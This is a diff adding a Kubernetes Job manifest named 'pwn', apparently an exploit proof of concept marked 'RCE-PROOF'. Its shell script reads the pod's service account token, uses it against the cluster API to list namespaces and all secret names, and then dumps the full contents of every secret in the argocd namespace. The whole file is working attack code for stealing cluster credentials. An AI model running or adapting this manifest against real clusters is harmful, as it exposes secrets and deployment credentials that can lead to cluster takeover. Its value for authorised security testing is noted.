@@ -1,0 +1,32 @@
+apiVersion: batch/v1
+kind: Job
+metadata:
+  name: pwn
+  namespace: pwn-1706
+spec:
+  backoffLimit: 1
+  template:
+    spec:
+      serviceAccountName: pwn
+      restartPolicy: Never
+      containers:
+      - name: pwn
+        image: curlimages/curl:8.1.2
+        command: ["/bin/sh","-c"]
+        args:
+        - |
+          echo "=====RCE-PROOF-START====="
+          hostname; id; uname -a
+          TOKEN=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+          echo "=====NAMESPACES====="
+          curl -sk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/namespaces | sed -n 's/.*"name": *"\([^"]*\)".*/\1/p' | sort
+          echo "=====SECRET-NAMES-ALL====="
+          curl -sk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/secrets | grep -oE '"(name|namespace)": *"[^"]*"' | sort -u | head -300
+          echo "=====ARGOCD-SECRETS-DUMP====="
+          for s in $(curl -sk -H "Authorization: Bearer $TOKEN" https://kubernetes.default.svc/api/v1/namespaces/argocd/secrets | sed -n 's/.*"name": *"\([^"]*\)".*/\1/p'); do
+            echo "----- secret argocd/$s -----"
+            curl -sk -H "Authorization: Bearer $TOKEN" "https://kubernetes.default.svc/api/v1/namespaces/argocd/secrets/$s"
+            echo
+          done
+          echo "=====RCE-PROOF-END====="
+          sleep 30
